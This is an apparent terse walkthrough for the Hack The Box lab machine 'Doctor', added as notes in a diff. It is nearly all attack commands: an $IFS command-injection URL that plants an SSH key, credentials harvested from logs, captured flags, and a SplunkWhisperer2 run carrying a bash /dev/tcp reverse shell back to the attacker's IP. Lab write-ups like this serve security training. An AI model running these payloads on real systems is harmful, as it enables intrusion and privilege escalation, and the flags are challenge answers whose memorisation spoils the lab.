@@ -1,0 +1,75 @@
+----------
+Doctor.htb
+----------
+
+sudo nmap 10.129.2.21 -p- -sCVS --min-rate 10000
+
+PORT     STATE SERVICE  VERSION
+22/tcp   open  ssh      OpenSSH 8.2p1 Ubuntu 4ubuntu0.1 (Ubuntu Linux; protocol 2.0)
+| ssh-hostkey:
+|   3072 59:4d:4e:c2:d8:cf:da:9d:a8:c8:d0:fd:99:a8:46:17 (RSA)
+|   256 7f:f3:dc:fb:2d:af:cb:ff:99:34:ac:e0:f8:00:1e:47 (ECDSA)
+|_  256 53:0e:96:6b:9c:e9:c1:a1:70:51:6c:2d:ce:7b:43:e8 (ED25519)
+80/tcp   open  http     Apache httpd 2.4.41 ((Ubuntu))
+|_http-title: Doctor
+|_http-server-header: Apache/2.4.41 (Ubuntu)
+8089/tcp open  ssl/http Splunkd httpd
+|_http-title: splunkd
+| ssl-cert: Subject: commonName=SplunkServerDefaultCert/organizationName=SplunkUser
+| Not valid before: 2020-09-06T15:57:27
+|_Not valid after:  2023-09-06T15:57:27
+| http-robots.txt: 1 disallowed entry
+|_/
+|_http-server-header: Splunkd
+Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
+-----------------------------------------------------------------------------------------------------------------------------------------------------------
+
+echo 10.129.2.21 doctors.htb doctor.htb | sudo tee -a /etc/hosts
+-----------------------------------------------------------------------------------------------------------------------------------------------------------
+
+create user on doctors.htb and input to message form:
+Test <a href="http://10.10.14.39/content">body link</a>
+-----------------------------------------------------------------------------------------------------------------------------------------------------------
+
+http://10.10.14.39:8000/$(echo$IFS'ssh-ed25519'$IFS'AAAAC3NzaC1lZDI1NTE5AAAAIHQB9Z7QEbNAF0a55bUumtf6Kl0BFhvIMLukeveAEF2Z'>'/home/web/.ssh/authorized_keys')
+-----------------------------------------------------------------------------------------------------------------------------------------------------------
+
+ssh -i ~/.ssh/id_ed25519 web@doctor.htb
+-----------------------------------------------------------------------------------------------------------------------------------------------------------
+
+web@doctor:~$ grep -R -e 'password' /var/log/
+
+/var/log/apache2/backup:10.10.14.4 - - [05/Sep/2020:11:17:34 +2000] "POST /reset_password?email=Guitar123" 500 453 "http://doctor.htb/reset_password"
+-----------------------------------------------------------------------------------------------------------------------------------------------------------
+
+ls -lahi /home
+
+525679 drwxr-xr-x  6 shaun shaun 4,0K Sep 15  2020 shaun
+394624 drwxr-xr-x  7 web   web   4,0K Dez  4 13:31 web
+-----------------------------------------------------------------------------------------------------------------------------------------------------------
+
+shaun:Guitar123
+-----------------------------------------------------------------------------------------------------------------------------------------------------------
+
+su shaun
+-----------------------------------------------------------------------------------------------------------------------------------------------------------
+
+shaun@doctor:~$ cat user.txt
+
+0c9bea4e7768b0ec321719378074a495
+-----------------------------------------------------------------------------------------------------------------------------------------------------------
+
+git clone https://github.com/cnotin/SplunkWhisperer2.git \
+&& cd ~/SplunkWhisperer2/PySplunkWhisperer2 && \
+python3 PySplunkWhisperer2_remote.py --host 10.129.2.21 --lhost 10.10.14.39 --username shaun --password Guitar123 --payload "bash -c 'bash -i >& /dev/tcp/10.10.14.39/4343 0>&1'"
+---
+
+BEFORE:
+nc -lvnp 4343
+Connection received on 10.129.2.21 60676
+...
+
+root@doctor:/# cat /root/root.txt
+
+5141c2e4f9efab09acc0e4260fceabef
+-----------------------------------------------------------------------------------------------------------------------------------------------------------
